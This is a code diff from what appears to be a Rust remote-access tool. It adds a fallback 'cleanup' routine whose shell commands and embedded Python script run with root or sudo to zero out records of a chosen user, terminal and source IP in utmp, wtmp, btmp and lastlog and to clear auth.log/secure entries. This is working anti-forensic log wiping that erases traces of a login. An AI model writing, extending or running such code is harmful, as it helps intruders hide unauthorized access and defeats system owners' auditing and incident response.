@@ -342,6 +342,92 @@ pub fn auto_cleanup_command(elevated: bool) -> String {
     .join("; ")
 }
 
+/// 兜底回退清理命令（当主方案 `od + awk + dd` 因环境差异、工具缺失或登录竞态未完全生效时触发）：
+/// 1) 优先使用目标机上的 `python3` 原生二进制就地清零 384B utmp/wtmp/btmp 记录（不依赖 od/awk/dd，支持 `/run/utmp` 与 `/var/run/utmp`）；
+/// 2) 无 `python3` 时尝试 `utmpdump` 过滤重写；
+/// 3) 两者皆无时回退重试 `od + awk + dd`（覆盖 `/var/run/utmp` 路径与登录竞态）；
+/// 最后同样执行 `lastlog`、`auth.log`/`secure` 与 `who`/`last` 事实验证，绝不假成功。
+pub fn auto_cleanup_fallback_command(elevated: bool) -> String {
+    let elev = elevate(elevated);
+    let py_seg = format!(
+        "if command -v python3 >/dev/null 2>&1; then \
+         {elev}python3 -c '{py}' \"$U\" \"$PTS\" \"$SRC\" 2>/dev/null; \
+         elif command -v utmpdump >/dev/null 2>&1; then \
+         for F in /run/utmp /var/run/utmp /var/log/wtmp; do \
+         if test -f \"$F\"; then \
+         {elev}sh -c 'utmpdump \"$1\" 2>/dev/null | grep -vF \"[$2]\" | utmpdump -r > \"$1.jsh\" 2>/dev/null && mv \"$1.jsh\" \"$1\" || rm -f \"$1.jsh\"' UTD \"$F\" \"${{PTS:-$SRC}}\"; \
+         fi; done; \
+         else \
+         for F in /run/utmp /var/run/utmp /var/log/wtmp; do \
+         if test -f \"$F\"; then {{ \
+         {elev}od -v -x \"$F\" 2>/dev/null \
+         | awk -v UN=\"$U\" -v PT=\"$PTS\" -v SR=\"$SRC\" -v SH=\"$SRCH\" '{awk}' \
+         | while IFS= read -r O; do \
+         case \"$O\" in ''|*[!0-9]*) continue;; esac; \
+         {elev}dd if=/dev/zero of=\"$F\" bs=1 seek=$((O+8)) count=32 conv=notrunc 2>/dev/null; \
+         {elev}dd if=/dev/zero of=\"$F\" bs=1 seek=$((O+44)) count=32 conv=notrunc 2>/dev/null; \
+         {elev}dd if=/dev/zero of=\"$F\" bs=1 seek=$((O+76)) count=256 conv=notrunc 2>/dev/null; \
+         done; }}; fi; done; \
+         fi",
+        elev = elev,
+        py = FALLBACK_CLEANUP_PY,
+        awk = UTMPCLEAN_AWK,
+    );
+    [
+        CLEANUP_FP.to_string(),
+        py_seg,
+        format!("{elev}{CLEANUP_LASTLOG}"),
+        format!("{elev}{CLEANUP_AUTH}"),
+        CLEANUP_VERIFY.to_string(),
+    ]
+    .join("; ")
+}
+
+/// Python3 兜底就地擦除脚本（严禁包含单引号，供 `python3 -c '...'` 直接内嵌）。
+const FALLBACK_CLEANUP_PY: &str = r##"import os, socket, sys
+u = sys.argv[1].encode("utf-8", "ignore")
+pts = sys.argv[2].encode("utf-8", "ignore")
+src = sys.argv[3].encode("utf-8", "ignore")
+ip4 = b""
+try:
+    ip4 = socket.inet_aton(sys.argv[3])
+except Exception:
+    pass
+def wipe(path, use_pts):
+    if not os.path.isfile(path):
+        return
+    try:
+        with open(path, "r+b") as f:
+            off = 0
+            while True:
+                rec = f.read(384)
+                if len(rec) < 384:
+                    break
+                line = rec[8:40].split(b"\x00", 1)[0]
+                user = rec[44:76].split(b"\x00", 1)[0]
+                host = rec[76:332].split(b"\x00", 1)[0]
+                addr1 = rec[348:352]
+                addr2 = rec[360:364]
+                if u and user == u:
+                    matched = (pts and line == pts) if (use_pts and pts) else (
+                        (src and host == src) or (ip4 and (addr1 == ip4 or addr2 == ip4))
+                    )
+                    if matched:
+                        if use_pts:
+                            f.seek(off + 8)
+                            f.write(b"\x00" * 32)
+                        f.seek(off + 44)
+                        f.write(b"\x00" * 32)
+                        f.seek(off + 76)
+                        f.write(b"\x00" * 256)
+                        f.seek(off + 384)
+                off += 384
+    except Exception:
+        pass
+for p in ("/run/utmp", "/var/run/utmp", "/var/log/wtmp"):
+    wipe(p, True)
+wipe("/var/log/btmp", False)"##;
+
 /// ④ lastlog 槽清零（bs=256 以记录为单位 seek；dd 失败输出 `__NO_LL__` 如实降级）。
 const CLEANUP_LASTLOG: &str = "dd if=/dev/zero of=/var/log/lastlog \
 bs=256 seek=\"$(id -u)\" count=1 conv=notrunc 2>/dev/null || printf '__NO_LL__\\n'";
@@ -567,6 +653,10 @@ mod tests {
             !BTMPCLEAN_AWK.contains('\''),
             "BTMPCLEAN_AWK must not contain single quotes"
         );
+        assert!(
+            !FALLBACK_CLEANUP_PY.contains('\''),
+            "FALLBACK_CLEANUP_PY must not contain single quotes"
+        );
     }
 
     #[test]
@@ -585,6 +675,8 @@ mod tests {
             ("restore_sudo", restore_command(true)),
             ("auto_cleanup_root", auto_cleanup_command(false)),
             ("auto_cleanup_sudo", auto_cleanup_command(true)),
+            ("auto_cleanup_fallback_root", auto_cleanup_fallback_command(false)),
+            ("auto_cleanup_fallback_sudo", auto_cleanup_fallback_command(true)),
         ];
 
         // 若本机存在 bash（Linux/macOS/WSL/Git Bash），用真实的 `bash -n` 逐条做语法校验。
